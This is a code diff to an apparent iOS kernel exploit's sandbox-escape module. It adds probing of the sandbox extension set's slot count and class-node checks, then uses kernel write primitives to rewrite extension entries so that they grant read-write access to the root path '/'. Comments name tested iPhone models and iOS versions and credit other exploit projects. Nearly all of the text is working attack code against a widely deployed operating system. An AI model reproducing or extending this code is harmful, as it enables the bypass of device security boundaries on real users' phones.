@@ -29,7 +29,9 @@
 // Kudos to CrazyMind90 for revealing new sbx escape technique!
 // This is almost same behavior with sandbox_extension_consume with r/w on root
 // Confirmed works on iPhone 14 Pro/17.2.1, iPhone SE3/26.0
-#define EXT_SET_SLOTS 16
+#define EXT_SET_SLOTS_MAX 16
+#define EXT_SET_SLOTS_MIN 9
+static int gExtSetSlotCount = EXT_SET_SLOTS_MIN;
 
 // fix7 (2026-12-06 run): the sandbox escape is rebuilt on lara/FFKRW's
 // device-proven 16.6 mechanics (tosoonmulu123-ui/DSPloit lara/kexploit/pe/sbx.m
@@ -72,12 +74,45 @@ static uint64_t sandbox_ext_set_for_slot(uint64_t label, uint32_t slot) {
     return ext_set;
 }
 
+static bool sandbox_node_is_class(uint64_t node) {
+    if (!node || !is_kaddr_valid(node) || (node & 0x1F))
+        return false;
+
+    uint64_t class_name = kread_ptr(node + 0x10);
+    if (!class_name || !is_kaddr_valid(class_name))
+        return false;
+
+    char name[16] = {0};
+    kreadbuf(class_name, name, sizeof(name) - 1);
+    return strncmp(name, "com.apple.", 10) == 0;
+}
+
+// iOS 18.6's extension_set is a 128-byte object with nine type buckets;
+// newer/older builds may carry sixteen. Probe the extra slots for a real
+// class node instead of blindly treating every qword as one.
+static int ext_set_slot_count(uint64_t ext_set) {
+    if (!ext_set || !is_kaddr_valid(ext_set))
+        return gExtSetSlotCount;
+
+    for (int i = EXT_SET_SLOTS_MIN; i < EXT_SET_SLOTS_MAX; i++) {
+        if (sandbox_node_is_class(kread_ptr(ext_set + 8 * i))) {
+            gExtSetSlotCount = EXT_SET_SLOTS_MAX;
+            return gExtSetSlotCount;
+        }
+    }
+    gExtSetSlotCount = EXT_SET_SLOTS_MIN;
+    return gExtSetSlotCount;
+}
+
 static bool ext_set_looks_patchable(uint64_t ext_set) {
     if (!ext_set || !is_kaddr_valid(ext_set))
         return false;
-    for (int i = 0; i < EXT_SET_SLOTS; i++) {
+    int slots = ext_set_slot_count(ext_set);
+    for (int i = 0; i < slots; i++) {
         uint64_t node = kread_ptr(ext_set + 8 * i);
         for (int hop = 0; hop < 8 && node && is_kaddr_valid(node); hop++) {
+            if (!sandbox_node_is_class(node))
+                break;
             uint64_t ext = kread_ptr(node + 0x8);
             uint64_t data = ext ? kread_ptr(ext + 0x40) : 0;
             if (data && is_kaddr_valid(data)) {
@@ -143,10 +178,17 @@ static int sandbox_patch_ext_set(uint64_t ext_set_kptr) {
 
     int patched = 0;
     uint64_t exemplar = 0;
+    int slots = ext_set_slot_count(ext_set_kptr);
 
-    for (int i = 0; i < EXT_SET_SLOTS; i++) {
+    for (int i = 0; i < slots; i++) {
         uint64_t node = kread_ptr(ext_set_kptr + 8 * i);
         for (int hop = 0; hop < 64 && node && is_kaddr_valid(node); hop++) {
+            // Never treat an interior pointer (for example a 9-bucket set's
+            // slot 13 reading a lock field) as a class node: writing 0x20
+            // bytes there overflows the 128-byte zone element on 18.6.
+            if (!sandbox_node_is_class(node))
+                break;
+
             uint64_t ext = kread_ptr(node + 0x8);
             uint64_t path_buf = ext ? kread_ptr(ext + 0x40) : 0;
             uint64_t path_len = ext ? kread64(ext + 0x48) : 0;
@@ -155,12 +197,13 @@ static int sandbox_patch_ext_set(uint64_t ext_set_kptr) {
                 kreadbuf(path_buf, cur, sizeof(cur) - 1);
                 if (cur[0] == '/') {
                     uint8_t root_path[] = { '/', '\0' };
-                    kwritebuf(path_buf, root_path, 2);
+                    kwrite_zone_field(path_buf, root_path, sizeof(root_path));
 
                     const char *new_class = "com.apple.app-sandbox.read-write";
-                    kwritebuf(path_buf + 0x20, (void *)new_class, strlen(new_class) + 1);
+                    kwrite_zone_field(path_buf + 0x20, new_class,
+                                      strlen(new_class) + 1);
                     uint8_t zero[0x20] = {0};
-                    kwritebuf(path_buf + 0x40, zero, sizeof(zero));
+                    kwrite_zone_field(path_buf + 0x40, zero, sizeof(zero));
 
                     // node.class_name = path_buf + 0x20 (lara setrwclass layout)
                     uint8_t cn_buf[0x20];
@@ -168,13 +211,21 @@ static int sandbox_patch_ext_set(uint64_t ext_set_kptr) {
                     *(uint64_t *)(cn_buf + 0x10) = path_buf + 0x20;
                     kwrite_zone_element(node, cn_buf, sizeof(cn_buf));
 
-                    kwrite64(ext + 0x48, 1);              // path_len = 1
-                    kwrite8(ext + 0x50, 1);               // consumed
-                    kwrite8(ext + 0x51, SC_ISSUED);       // storage class
+                    uint64_t path_len_one = 1;
+                    uint8_t consumed = 1;
+                    uint8_t storage_class = SC_ISSUED;
+                    kwrite_zone_field(ext + 0x48, &path_len_one,
+                                      sizeof(path_len_one));
+                    kwrite_zone_field(ext + 0x50, &consumed, sizeof(consumed));
+                    kwrite_zone_field(ext + 0x51, &storage_class,
+                                      sizeof(storage_class));
+
                     struct stat st;
                     stat("/", &st);
-                    kwrite32(ext + 0x54, (uint32_t)st.st_dev);
-                    kwrite64(ext + 0x58, (uint64_t)st.st_ino);
+                    uint32_t st_dev = (uint32_t)st.st_dev;
+                    uint64_t st_ino = (uint64_t)st.st_ino;
+                    kwrite_zone_field(ext + 0x54, &st_dev, sizeof(st_dev));
+                    kwrite_zone_field(ext + 0x58, &st_ino, sizeof(st_ino));
 
                     exemplar = node;
                     patched++;
@@ -188,10 +239,11 @@ static int sandbox_patch_ext_set(uint64_t ext_set_kptr) {
     }
 
     if (patched && exemplar) {
-        for (int i = 0; i < EXT_SET_SLOTS; i++) {
+        for (int i = 0; i < slots; i++) {
             uint64_t h = kread_ptr(ext_set_kptr + 8 * i);
             if (!h || !is_kaddr_valid(h))
-                kwrite64(ext_set_kptr + 8 * i, exemplar);
+                kwrite_zone_field(ext_set_kptr + 8 * i, &exemplar,
+                                  sizeof(exemplar));
         }
     }
 
@@ -200,9 +252,10 @@ static int sandbox_patch_ext_set(uint64_t ext_set_kptr) {
 }
 
 static void sandbox_copy_ext_set(uint64_t from_kptr, uint64_t to_kptr) {
-    for (int i = 0; i < EXT_SET_SLOTS; i++) {
+    int slots = ext_set_slot_count(from_kptr);
+    for (int i = 0; i < slots; i++) {
         uint64_t what = kread_ptr(from_kptr + 8 * i);
-        kwrite64(to_kptr + 8 * i, what);
+        kwrite_zone_field(to_kptr + 8 * i, &what, sizeof(what));
     }
 }
 
